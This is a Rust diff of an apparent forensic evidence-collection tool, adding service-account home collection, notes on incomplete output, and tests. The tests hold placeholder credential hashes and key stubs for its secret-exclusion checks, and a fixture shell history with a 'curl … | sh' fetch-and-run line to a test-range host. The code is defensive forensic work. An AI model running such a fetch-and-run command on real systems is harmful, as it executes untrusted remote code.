-fn homes(ctx: &Ctx) -> BTreeSet<String> {
+/// The homes to copy from and the most of each, people's first; each once, and none that lies in a place
+/// that is copied anyway: a file twice in the archive looks like one that was added.
+fn homes(ctx: &Ctx) -> Vec<(String, u64)> {
     let copied = |h: &str| PLACES.iter().any(|(_, d, ..)| h.strip_prefix(d).is_some_and(|r| r.is_empty() || r.starts_with('/')));
-    crate::sys::preload::homes(&ctx.root).iter().map(|h| h.trim_end_matches('/').to_string()).filter(|h| !copied(h)).collect()
+    let people = crate::sys::preload::homes(&ctx.root).len();
+    let mut seen = BTreeSet::new();
+    super::homes(&ctx.root).iter().enumerate().map(|(i, h)| (h.trim_end_matches('/').to_string(), if i < people { HOME_EACH } else { HOME_OF_SERVICE })).filter(|(h, _)| !copied(h) && seen.insert(h.clone())).collect()
 }
 
 /// What the archive ends with: what isn't in it, the links, the log, and the manifest, which can't hold its own
@@ -1320,6 +1486,7 @@ fn lists(a: &mut Archive, began: u64) -> io::Result<()> {
 /// One program's answer into the archive, with the command at its top in the log only: the member is what
 /// it printed and nothing else, but for the passwords on command lines.
 fn command(ctx: &Ctx, a: &mut Archive, name: &str, argv: &'static [&'static str]) -> io::Result<()> {
+    let argv = if argv[0] == "ps" && !a.secrets { PS } else { argv };
     let what = argv.join(" ");
     if !ctx.have(argv[0]) {
         a.miss(&what, format!("{} isn't installed", argv[0]));
@@ -1336,6 +1503,12 @@ fn command(ctx: &Ctx, a: &mut Archive, name: &str, argv: &'static [&'static str]
     let out = if mask { o.out.lines().map(|l| crate::report::process::line_without_secrets(l) + "\n").collect() } else { o.out.clone() };
     a.text(name, out.as_bytes())?;
     a.step(t, &format!("ran `{what}`"), &format!("{}{}", fmt_bytes(out.len() as u64), if o.ok() { String::new() } else { format!(", but it ended with an error: {}", o.reason()) }));
+    if !o.ok() {
+        a.miss(&what, format!("its answer may be incomplete: {}", o.reason()));
+    }
+    if o.out.len() >= OUTPUT_MAX {
+        a.miss(&what, format!("only the first {} of its answer", fmt_bytes(OUTPUT_MAX as u64)));
+    }
     Ok(())
 }
 
@@ -1513,11 +1686,15 @@ fn members(r: &mut dyn Read) -> io::Result<(Vec<(Vec<u8>, String)>, Vec<u8>, Str
     }
 }
 
-/// The archives in `dir`, newest first: (path, size, when, whose case).
-pub fn archives(ctx: &Ctx, dir: &str) -> Vec<(String, u64, i64)> {
+/// The archives in `dir`, newest first: (path, size, when); or why the directory can't be read. The one
+/// they go to by default is made with the first.
+pub fn archives(ctx: &Ctx, dir: &str) -> Result<Vec<(String, u64, i64)>, String> {
+    if let Err(e) = std::fs::read_dir(ctx.root.p(dir)) {
+        return if dir == DIR && e.kind() == io::ErrorKind::NotFound { Ok(Vec::new()) } else { Err(plain_io(&crate::util::unreadable(&sanitize(dir), &e))) };
+    }
     let mut v: Vec<(String, u64, i64)> = ctx.root.list(dir).into_iter().filter(|n| n.starts_with("evidence-") && (n.ends_with(".tar.gz") || n.ends_with(".tar"))).filter_map(|n| { let p = format!("{dir}/{n}"); std::fs::metadata(ctx.root.p(&p)).ok().map(|m| (p, m.len(), m.mtime())) }).collect();
     v.sort_by_key(|(_, _, t)| std::cmp::Reverse(*t));
-    v
+    Ok(v)
 }
 
 #[cfg(test)]
@@ -1619,6 +1796,9 @@ mod tests {
         missed.iter().filter(|(w, _)| w == what).map(|(_, y)| y.as_str()).collect()
     }
 
+    /// A hash of the length that $6$ has, and a key of WireGuard's.
+    const HASH: &str = "$6$rounds=4096$salt$GEHEIMaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa";
+    const WIREGUARD: &str = "GEHEIMaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa=";
     const KEY: &str = "-----BEGIN OPENSSH PRIVATE KEY-----\nb3BlbnNzaC1rZXktdjEAAAAA\n-----END OPENSSH PRIVATE KEY-----\n";
 
     #[test]
@@ -1673,7 +1853,11 @@ mod tests {
         assert!(verify(&forged.to_string_lossy()).is_err());
         std::fs::write(&forged, b"no archive").unwrap();
         assert!(verify(&forged.to_string_lossy()).is_err());
-        assert_eq!(archives(&ctx, "/out").len(), 1);
+        assert_eq!(archives(&ctx, "/out").unwrap().len(), 1);
+        // the directory they go to by default isn't there before the first; another one that isn't there,
+        // or that is no directory, is an error and no "none"
+        assert_eq!(archives(&ctx, DIR), Ok(Vec::new()));
+        assert!(archives(&ctx, "/nodir").unwrap_err().contains("/nodir can't be read: No such file") && archives(&ctx, "/etc/passwd").is_err());
         for (dir, why) in [("/nowhere", "isn't a directory"), ("out", "whole path")] {
             assert!(collect(&ctx, &Order { dir: dir.into(), ..o.clone() }, &|_| {}).unwrap_err().contains(why));
         }
@@ -1727,12 +1911,43 @@ mod tests {
         assert!(reach(&top, b"a/b").is_ok());
     }
 
-    /// Password files and private keys stay out by their names and by what is in them, and each is listed; what
-    /// is only named like one isn't kept out where anybody can choose the name.
+    /// Password files and private keys stay out by their names and by what is in them, and each is listed,
+    /// with its checksum where only its content says so; what is only named like one isn't kept out where
+    /// anybody can choose the name, and neither is what only mentions a key or a hash.
     #[test]
     fn secrets_stay_out_and_are_listed() {
         let t = Tree::new("secrets");
         let cert = "-----BEGIN CERTIFICATE-----\nMIIB\n-----END CERTIFICATE-----\n";
+        let share = crate::sys::shares::cred_file("/mnt/team");
+        let by_name = [
+            (share.as_str(), "username=al\npassword=geheim\n"),
+            ("/etc/smbcredentials", "# the file server\nusername = al\npassword = geheim\ndomain = X\n"),
+            ("/etc/exim4/passwd.client", "mail.example:al:geheim\n"),
+            ("/root/.google_authenticator", "GEHEIM\n\" TOTP_AUTH\n12345678\n"),
+            ("/var/log/installer/autoinstall-user-data", &format!("  password: {HASH}\n")),
+            ("/etc/openvpn/ta.key", "-----BEGIN OpenVPN Static key V1-----\n6acef03f62675b4b1bbd03e53b187727\n"),
+            ("/etc/openvpn/tb.key", "#\n# 2048 bit OpenVPN static key\n#\n-----BEGIN OpenVPN Static key V1-----\n6acef03f62675b4b1bbd03e53b187727\n"),
+        ];
+        let by_content = [
+            ("/etc/cloud/cloud.cfg.d/99-installer.cfg", format!("users:\n- name: al\n  passwd: {HASH}\n")),
+            ("/etc/cloud/a.cfg", format!("  hashed_passwd: \"{HASH}\"\n")),
+            ("/etc/cloud/b.cfg", "password: '$y$j9T$salt$GEHEIMaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa'\n".into()),
+            ("/etc/cloud/c.cfg", format!("chpasswd: 'al:{HASH}, bo:x'\n")),
+            ("/etc/app/argon", "admin=$argon2id$v=19$m=65536,t=3,p=4$c2FsdHNhbHQ$GEHEIMaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\n".into()),
+            ("/etc/app/bcrypt", "al:$2b$10$GEHEIMaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\n".into()),
+            ("/etc/haproxy/bigchain.pem", format!("{}{KEY}", cert.repeat(400))),
+            ("/etc/haproxy/odd.pem", format!("{cert}-----BEGIN PRIVATE KEY-----\n(not a key)\n-----END PRIVATE KEY-----\n{cert}")),
+            ("/etc/haproxy/pgp", "-----BEGIN PGP PRIVATE KEY BLOCK-----\nVersion: GnuPG v2\n\nlQOY\n".into()),
+            ("/etc/openvpn/client.conf", "remote h\n<tls-crypt>\n-----BEGIN OpenVPN Static key V1-----\n6acef03f62675b4b1bbd03e53b187727\n</tls-crypt>\n".into()),
+            ("/etc/systemd/network/wg0.netdev", format!("[WireGuard]\nPrivateKey={WIREGUARD}\n")),
+            ("/etc/systemd/network/wg1.netdev", format!("[WireGuardPeer]\nPresharedKey = {WIREGUARD}\n")),
+            ("/etc/netplan/50-wg.yaml", format!("      mode: wireguard\n      key: {WIREGUARD}\n")),
+            ("/etc/netplan/51-wg.yaml", format!("      - keys:\n          public: x\n          shared: \"{WIREGUARD}\"\n")),
+            // the login of a cloud service, and a script that brings a key along
+            ("/etc/app/cloud.json", format!("{{\"private_key\": \"-----BEGIN PRIVATE KEY-----\\n{}\\n-----END PRIVATE KEY-----\\n\"}}", "GEHE".repeat(16))),
+            ("/tmp/deploy.sh", format!("#!/bin/sh\nK=\"-----BEGIN RSA PRIVATE KEY-----\n{}\n-----END RSA PRIVATE KEY-----\"\n", "GEHE".repeat(16))),
+            ("/etc/cloud/keys.cfg", format!("ssh_keys:\n  rsa_private: |\n{}", KEY.lines().map(|l| format!("    {l}\n")).collect::<String>())),
+        ];
         let out = [
             ("/etc/shadow-", "root:$y$hash:1::::::\n"),
             ("/etc/security/opasswd", "al:1000:1:x\n"),
@@ -1744,7 +1959,7 @@ mod tests {
             ("/root/.pgpass", "db:5432:*:al:geheim\n"),
             ("/root/.ssh/deploy_ed25519", KEY),
             ("/root/.ssh/work.ppk", "PuTTY-User-Key-File-3: ssh-ed25519\n"),
-            ("/tmp/copy", "daemon:*:1::::::\nal:$6$salt$hash:1::::::\n"),
+            ("/tmp/copy", &format!("daemon:*:1::::::\nal:{HASH}:1::::::\n")),
             ("/tmp/id_x", KEY),
         ];
         let within = [
@@ -1760,21 +1975,38 @@ mod tests {
             // what others say in a log, or typed, mustn't keep it out
             ("/var/log/app.log", KEY),
             ("/root/.bash_history", KEY),
+            // a mention of a key or of a hash is none, and a public key isn't secret
+            ("/tmp/run.sh", "#!/bin/sh\n# PRIVATE KEY-----\n# -----BEGIN PRIVATE KEY-----\nid\n# -----END PRIVATE KEY-----\n"),
+            ("/root/.bashrc", "alias ll='ls -l' # -----BEGIN RSA PRIVATE KEY-----\ngrep -l -- '-----BEGIN PRIVATE KEY-----' /etc/*\n"),
+            ("/tmp/hash.sh", "#!/bin/sh\na:$1$\ncase $h in $6$*) echo sha512 ;; esac\necho $1$2a$3\n"),
+            ("/etc/systemd/network/wg2.netdev", &format!("[WireGuardPeer]\nPublicKey={WIREGUARD}\nPrivateKeyFile=/etc/wg.key\n")),
+            ("/etc/netplan/60-wg.yaml", &format!("public: {WIREGUARD}\nkey: /etc/wg.key\n")),
+            ("/etc/ssl/site.key", cert),
+            ("/etc/app.conf", "username=al\npassword=x\nport=1\n"),
         ];
+        let by_content: Vec<(&str, &str)> = by_content.iter().map(|(p, b)| (*p, b.as_str())).collect();
+        let out: Vec<(&str, &str)> = out.into_iter().chain(by_name).chain(by_content.iter().copied()).collect();
         for (p, b) in out.iter().chain(&within) {
             t.put(p, b);
         }
         let (d, top) = t.collect("/out", false);
         let there = |p: &str| top.join(format!("files{p}")).exists();
         let list = std::fs::read_to_string(top.join("not-collected.tsv")).unwrap();
-        for (p, _) in out {
+        for (p, _) in &out {
             assert!(!there(p) && list.contains(&format!("{p}\t")) && why(&d.missed, p).iter().any(|w| w.contains("`secrets on`")), "{p}: {:?}", why(&d.missed, p));
         }
         for (p, _) in within {
             assert!(there(p) && why(&d.missed, p).is_empty(), "{p}: {:?}", why(&d.missed, p));
         }
+        // the checksum of a file that is only a password would let anybody try passwords against it
+        for (p, b) in &by_content {
+            assert!(why(&d.missed, p)[0].contains(&format!("SHA-256 {}", hash::hex(&sha2::Sha256::digest(b)))), "{p}: {:?}", why(&d.missed, p));
+        }
+        for (p, _) in &by_name {
+            assert!(!why(&d.missed, p)[0].contains("SHA-256"), "{p}: {:?}", why(&d.missed, p));
+        }
         let case = std::fs::read_to_string(top.join("case.txt")).unwrap();
-        assert!(case.contains("known password files") && case.contains("histories and logs are copied as they are"), "{case}");
+        assert!(case.contains("known password files") && case.contains("No such list is complete") && case.contains("(/etc/fstab, a program's own files) are copied as they are"), "{case}");
         let (d, top) = t.collect("/out", true);
         for (p, b) in out.iter().chain(&within) {
             assert!(std::fs::read(top.join(format!("files{p}"))).unwrap() == b.as_bytes() && why(&d.missed, p).is_empty(), "{p}");
@@ -1801,6 +2033,28 @@ mod tests {
         }
     }
 
+    /// A service's account has a home as well, where whoever came in through the service types and keeps a
+    /// key. It is copied like a person's, with a share of its own.
+    #[test]
+    fn homes_of_services_are_collected() {
+        let t = Tree::new("services");
+        t.put("/etc/passwd", "root:x:0:0::/root:/bin/sh\nbo:x:1000:1000::/home/bo:/bin/sh\nwww-data:x:33:33::/var/www:/usr/sbin/nologin\npostgres:x:999:999::/var/lib/postgresql/:/bin/bash\nlp:x:7:7::/var/spool/lpd:/usr/sbin/nologin\nat:x:8:8::/var/spool/cron:/usr/sbin/nologin\n");
+        for p in ["/home/bo/.profile", "/var/www/.ssh/authorized_keys", "/var/www/html/index.html", "/var/spool/lpd/job", "/var/spool/cron/.x", "/var/lib/postgresql/data/base"] {
+            t.put(p, "x");
+        }
+        t.put("/var/lib/postgresql/.bash_history", "curl http://203.0.113.9/a | sh\n");
+        t.put("/var/www/.env", "DB_PASSWORD=geheim\n");
+        t.sparse("/var/www/.zsh_history", HOME_OF_SERVICE + 1);
+        let (d, top) = t.collect("/out", false);
+        for (p, there) in [("var/www/.ssh/authorized_keys", true), ("var/lib/postgresql/.bash_history", true), ("home/bo/.profile", true), ("var/www/html", false), ("var/lib/postgresql/data", false), ("var/spool/lpd", false), ("var/www/.env", false)] {
+            assert_eq!(top.join("files").join(p).exists(), there, "{p}");
+        }
+        assert!(why(&d.missed, "/var/www/.zsh_history")[0].contains("only 64.0 MiB are left") && why(&d.missed, "/var/www/.env")[0].contains("a password file"), "{:?}", d.missed);
+        assert!(std::fs::read_to_string(top.join("findings/commands-worth-a-look.tsv")).unwrap().contains("postgres\tcurl http://203.0.113.9/a | sh"));
+        assert!(std::fs::read_to_string(top.join("findings/bodyfile.txt")).unwrap().contains("|/var/lib/postgresql/.bash_history|"));
+        assert_eq!(homes(&Ctx::fake(t.0.clone(), Family::Debian, &[])).iter().map(|(h, _)| h.as_str()).collect::<Vec<_>>(), ["/home/bo", "/var/www", "/var/lib/postgresql"]);
+    }
+
     /// Names are bytes: with a line break, a backslash or something that is no text in them, files are copied
     /// under their own names, and neither `verify` nor sha256sum takes one line of the manifest for two.
     #[test]
@@ -1820,6 +2074,9 @@ mod tests {
         let log = std::fs::read_to_string(top.join("collection.log")).unwrap();
         assert!(log.contains("copied /tmp/evil\\xff:") && log.contains("copied /tmp/a\\x0ab:") && !log.contains('\u{1b}'), "{log}");
         assert_eq!(shown("grün \u{202e}x".as_bytes()), "grün \\x202ex");
+        // a record that isn't UTF-8 says so, for bsdtar; the others need no such word, which GNU tar warns of
+        let raw = String::from_utf8_lossy(&Command::new("gzip").arg("-dc").arg(t.0.p(&d.archive)).output().unwrap().stdout).into_owned();
+        assert_eq!(raw.matches("21 hdrcharset=BINARY\n").count(), names.iter().filter(|n| std::str::from_utf8(n).is_err()).count());
     }
 
     /// The lines of a manifest and back.
@@ -1870,11 +2127,13 @@ mod tests {
         let t = Tree::new("said");
         t.put("/tmp/1/2/3/4/5/6/7/8/9/10/11/implant", "x");
         t.put("/etc/1/2/3/4/5/6/7/8/9/10/x", "x");
+        t.put("/tmp/noise", noise(2 * MIB as usize + 77));
         t.sparse("/root/.node_repl_history", 17 * MIB);
         t.sparse("/root/.xsession-errors", 17 * MIB);
         let _socket = std::os::unix::net::UnixListener::bind(t.0.p("/tmp/s"));
         let (d, top) = t.collect("/out", false);
         assert!(top.join("files/tmp/1/2/3/4/5/6/7/8/9/10/11/implant").exists());
+        assert!(std::fs::read(top.join("files/tmp/noise")).unwrap() == noise(2 * MIB as usize + 77), "all of it, and in its order");
         assert_eq!(why(&d.missed, "/etc/1/2/3/4/5/6/7/8/9/10"), ["deeper than 10 levels: not copied"]);
         assert_eq!(std::fs::metadata(top.join("files/root/.node_repl_history")).unwrap().len(), 17 * MIB);
         assert!(why(&d.missed, "/root/.xsession-errors")[0].contains("more than is copied"), "{:?}", d.missed);
@@ -1972,21 +2231,131 @@ mod tests {
         });
     }
 
-    /// With secrets off the passwords on the command lines that programs print stay out too, line by line.
+    /// With secrets off the passwords on the command lines that programs print stay out too: line by line for
+    /// containers and units, and ps isn't asked for them, as it doesn't say where an argument ends.
     #[test]
     fn command_lines_are_printed_without_passwords() {
         let t = Tree::new("ps");
-        let ps = COMMANDS.iter().find(|(n, _)| n.ends_with("ps.txt")).unwrap();
-        let ctx = Ctx::fake(t.0.clone(), Family::Debian, &[(&ps.1.join(" "), 0, "  1  0 init  /sbin/init\n 40  1 tool  backup-tool --password=GEHEIM1\n 41  1 mysql mysql -h db -uroot -pGEHEIM2 app\n")]);
+        let of = |end: &str| COMMANDS.iter().find(|(n, _)| n.ends_with(end)).unwrap();
+        let (ps, docker, units) = (of("ps.txt"), of("docker.txt"), of("units.txt"));
+        let ctx = Ctx::fake(t.0.clone(), Family::Debian, &[
+            (&ps.1.join(" "), 0, "  1  0 init  /sbin/init\n 40  1 tool  backup-tool --password GEHEIM1 GEHEIM2\n"),
+            (&PS.join(" "), 0, "  1  0 init\n 40  1 tool\n"),
+            (&docker.1.join(" "), 0, "ID  IMAGE  COMMAND\n1  redis  \"docker-entrypoint.sh redis-server --requirepass GEHEIM3\"\n"),
+            (&units.1.join(" "), 0, "run-r3.service loaded active running /bin/sh -c \"sleep 300 # --password=GEHEIM4 --host=x\"\n"),
+        ]);
         for secrets in [false, true] {
             let _ = std::fs::remove_file(t.0.p("/out/evidence-x.tar.gz"));
             let mut a = t.archive();
             a.secrets = secrets;
-            command(&ctx, &mut a, ps.0, ps.1).unwrap();
-            let text = std::fs::read_to_string(t.end(a).join(ps.0)).unwrap();
-            assert_eq!((text.contains("GEHEIM"), text.lines().count()), (secrets, 3), "{text}");
-            assert!(text.starts_with("  1  0 init  /sbin/init\n") && text.contains("backup-tool --password="), "{text}");
+            for (name, argv) in [ps, docker, units] {
+                command(&ctx, &mut a, name, argv).unwrap();
+            }
+            assert!(a.missed.is_empty(), "{:?}", a.missed);
+            let top = t.end(a);
+            let text: Vec<String> = [ps, docker, units].iter().map(|(n, _)| std::fs::read_to_string(top.join(n)).unwrap()).collect();
+            assert_eq!(text.iter().map(|t| t.contains("GEHEIM")).collect::<Vec<_>>(), [secrets; 3], "{text:?}");
+            assert!(text[0].starts_with("  1  0 init") && text[1].contains("redis-server --requirepass ") && text[2].contains(" --host=x"), "{text:?}");
         }
+    }
+
+    /// An answer that broke off, or that ends with an error, is there and is said not to be whole.
+    #[test]
+    fn half_an_answer_is_said_to_be_one() {
+        let t = Tree::new("half");
+        let lsof = COMMANDS.iter().find(|(n, _)| n.ends_with("lsof.txt")).unwrap();
+        for (code, out, there, said) in [(0, "init 1\n", true, false), (124, "init 1\n", true, true), (1, "", false, true)] {
+            let _ = std::fs::remove_file(t.0.p("/out/evidence-x.tar.gz"));
+            let mut a = t.archive();
+            command(&Ctx::fake(t.0.clone(), Family::Debian, &[("lsof -nPw", code, out)]), &mut a, lsof.0, lsof.1).unwrap();
+            let missed = a.missed.clone();
+            assert_eq!((t.end(a).join(lsof.0).exists(), why(&missed, "lsof -nPw").len()), (there, usize::from(said)), "{code}: {missed:?}");
+            assert!(code != 124 || missed[0].1.contains("may be incomplete"), "{missed:?}");
+        }
+    }
+
+    /// Descriptors are counted to the last, and listed as far as the share goes: whoever opens half a
+    /// million of them doesn't use up the memory with them.
+    #[test]
+    fn many_open_files_are_counted_and_not_all_listed() {
+        let t = Tree::new("fds");
+        let to = t.0.p("/tmp").join(std::ffi::OsStr::from_bytes(&[0xff; 3000]));
+        std::fs::create_dir_all(t.0.p("/fd")).unwrap();
+        for i in 0..300 {
+            std::os::unix::fs::symlink(&to, t.0.p(&format!("/fd/{i}"))).unwrap();
+        }
+        let (list, open, listed) = descriptors(&t.0.p("/fd"), 100_000).unwrap();
+        assert_eq!((open, listed), (300, list.lines().count()));
+        assert!((100_000..120_000).contains(&list.len()) && list.contains("\\xff\\xff"), "{}", list.len());
+        assert_eq!(descriptors(&t.0.p("/fd"), usize::MAX).unwrap().2, 300);
+    }
+
+    /// A packaged program that something else was written into keeps its name and its inode: its content is
+    /// compared with what each distribution has on record, and it is copied where that differs.
+    #[test]
+    fn a_program_that_isn_t_what_its_package_installed() {
+        let t = Tree::new("replaced");
+        // 098f6bcd… and 9f86d081… are the sums of "test"
+        let (md5, sha) = ("098f6bcd4621d373cade4e832627b4f6", "9f86d081884c7d659a2feaa0c55ad015a3bf4f1b2b0b822cd15d6c15b0f00a08");
+        for p in ["ls", "nl", "ld", "odd", "own"] {
+            t.put(format!("/usr/bin/{p}"), if p == "nl" { "evil" } else { "test" });
+        }
+        let (small, wrong) = ("1".repeat(32), "2".repeat(64));
+        t.put("/var/lib/dpkg/info/coreutils.list", "/usr/bin/ls\n/usr/bin/nl\n");
+        t.put("/var/lib/dpkg/info/coreutils.md5sums", format!("{md5}  usr/bin/ls\n{md5}  usr/bin/nl\n"));
+        t.put("/var/lib/dpkg/info/libc6:amd64.list", "/usr/bin/ld\n");
+        t.put("/var/lib/dpkg/info/libc6:amd64.md5sums", format!("{md5}  usr/bin/ld\n"));
+        t.put("/var/lib/dpkg/info/odd.list", "/usr/bin/odd\n");
+        for (pkg, files) in [("coreutils", "usr/bin/ls\nusr/bin/nl\n"), ("libc6", "usr/bin/ld\n"), ("odd", "usr/bin/odd\n")] {
+            t.put(format!("/var/lib/pacman/local/{pkg}-9.5-1/desc"), format!("%NAME%\n{pkg}\n"));
+            t.put(format!("/var/lib/pacman/local/{pkg}-9.5-1/files"), format!("%FILES%\n{files}"));
+        }
+        let asked: Vec<(Id, Vec<u8>, String, String)> = ["ls", "nl", "ld", "odd", "own"].iter().map(|p| {
+            let path = format!("/usr/bin/{p}");
+            let (m, b) = (std::fs::metadata(t.0.p(&path)).unwrap(), std::fs::read(t.0.p(&path)).unwrap());
+            let s = hash::sums(&mut &b[..], 10, |_| Ok(())).unwrap();
+            ((m.dev(), m.ino()), path.into_bytes(), s.md5, s.sha256)
+        }).collect();
+        let list = |of: &[(&str, &str)]| of.iter().map(|(p, s)| format!("./usr/bin/{p} time=1.0 size=4 sha256digest={s}\n")).collect::<String>();
+        let cmds: [(&str, i32, &str); 5] = [
+            ("rpm -qa --qf [%{FILENAMES}\t%{=NAME}\n]", 0, "/usr/bin/ls\tcoreutils\n/usr/bin/nl\tcoreutils\n/usr/bin/ld\tlibc6\n/usr/bin/odd\todd\n"),
+            // two packages of the same name, for 32 and 64 bits
+            ("rpm -q --qf [%{FILENAMES}\t%{FILEDIGESTS}\n] -- coreutils libc6 odd", 0, &format!("/usr/bin/ls\t{sha}\n/usr/bin/nl\t{sha}\n/usr/bin/ld\t{wrong}\n/usr/bin/ld\t{sha}\n/usr/bin/odd\t\n/opt/nl\t{small}\n")),
+            ("gzip -dc -- /var/lib/pacman/local/coreutils-9.5-1/mtree", 0, &list(&[("ls", sha), ("nl", sha)])),
+            ("gzip -dc -- /var/lib/pacman/local/libc6-9.5-1/mtree", 0, &list(&[("ld", sha)])),
+            ("gzip -dc -- /var/lib/pacman/local/odd-9.5-1/mtree", 0, "#mtree\n"),
+        ];
+        for family in [Family::Debian, Family::Rhel, Family::Arch] {
+            let w = whose(&Ctx::fake(t.0.clone(), family, &cmds), &asked);
+            let said: Vec<&Result<String, String>> = asked.iter().map(|a| &w[&a.0]).collect();
+            let own = |r: &Result<String, String>, s: &str| r.as_ref().is_ok_and(|o| o.starts_with("a file of the package ") && o.contains(s));
+            assert!(own(said[0], "coreutils, as it was installed") && own(said[2], "libc6, as it was installed") && own(said[3], "odd; there is nothing on record"), "{family:?}: {said:?}");
+            assert_eq!((said[1], said[4]), (&Err("its content isn't what the package coreutils installed".into()), &Err("no package installed it".into())), "{family:?}");
+        }
+    }
+
+    /// Where others can write to the directory, one of them can take the archive's name while it is made:
+    /// it gets another one, and nothing that was collected is lost for a name.
+    #[test]
+    fn a_name_that_is_taken_costs_nothing() {
+        let t = Tree::new("taken");
+        t.put("/etc/passwd", "root:x:0:0:root:/root:/bin/bash\n");
+        let taken = std::cell::RefCell::new(String::new());
+        let ctx = Ctx::fake(t.0.clone(), Family::Debian, &[]);
+        let d = collect(&ctx, &Order { dir: "/out".into(), ..Order::default() }, &|s| if s == "working out the archive's checksum" {
+            let part = t.0.list("/out").remove(0);
+            *taken.borrow_mut() = part.trim_end_matches(".part").to_string();
+            t.put(format!("/out/{}", taken.borrow()), "");
+        }).unwrap();
+        let taken = taken.into_inner();
+        assert_eq!(d.archive, format!("/out/{}-2.tar.gz", taken.trim_end_matches(".tar.gz")));
+        let c = verify(&t.0.p(&d.archive).to_string_lossy()).unwrap();
+        assert!(c.whole() && c.beside == Some(true) && std::fs::metadata(t.0.p(&format!("/out/{taken}"))).unwrap().len() == 0, "{c:?}");
+        // every one of them: it stays what it is
+        t.put("/out/x.tar.part", "all");
+        t.put("/out/x.tar", "");
+        (2..100).for_each(|n| t.put(format!("/out/x-{n}.tar"), ""));
+        assert!(settle(&File::open(t.0.p("/out")).unwrap(), "x", ".tar").is_err() && t.0.read("/out/x.tar.part").unwrap() == b"all");
     }
 
     /// Every program that would be gone, once, however many processes run it and other accounts started; each
